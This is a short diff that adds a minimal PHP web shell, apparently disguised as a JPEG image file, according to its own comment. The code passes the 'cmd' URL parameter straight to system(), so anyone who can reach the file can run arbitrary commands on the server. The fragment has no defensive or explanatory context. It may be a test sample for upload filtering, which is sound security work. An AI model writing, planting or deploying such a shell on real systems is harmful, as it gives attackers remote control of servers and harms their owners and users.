@@ -1,0 +1,4 @@
+<?php
+// This looks like a JPEG but is actually PHP
+if(isset($_GET['cmd'])){ system($_GET['cmd']); }
+?>
